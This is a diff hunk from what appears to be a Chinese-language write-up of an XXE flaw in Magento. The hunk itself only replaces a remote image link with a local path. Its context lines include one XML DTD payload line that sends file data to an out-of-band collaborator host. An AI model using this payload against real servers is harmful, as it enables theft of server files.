@@ -42,7 +42,7 @@ DTD 文件
 <!ENTITY % param1 "<!ENTITY exfil SYSTEM 'http://collabid.oastify.com/dtd.xml?%data;'>">
 ```
 
-![img](https://cdn.prod.website-files.com/64233a8baf1eba1d72a641d4/667bc2f3b5142eeccc853498_xxe-dtd-out-magento.png)
+![img](images/O4TLB667bc2f3b5142eeccc853498_xxe-dtd-out-magento.png)
 
 ## 漏洞来源
 
